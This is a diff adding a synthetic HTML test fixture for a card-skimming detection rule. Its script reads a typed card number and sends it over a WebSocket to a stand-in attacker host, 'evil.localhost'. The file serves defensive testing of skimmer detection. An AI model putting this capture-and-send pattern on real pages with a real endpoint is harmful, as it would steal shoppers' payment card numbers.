@@ -1,0 +1,29 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B11 (T11). Technique: typed PAN over a
+     WebSocket to the local sink (ws://, localhost only). Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T11 websocket</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        const socket = new WebSocket("ws://evil.localhost:8080/t11");
+        socket.addEventListener("open", () => {
+          socket.send(pan);
+          socket.close();
+          window.__cgSettled = { started };
+        });
+        socket.addEventListener("error", () => {
+          window.__cgSettled = { started, error: true };
+        });
+      });
+    </script>
+  </body>
+</html>
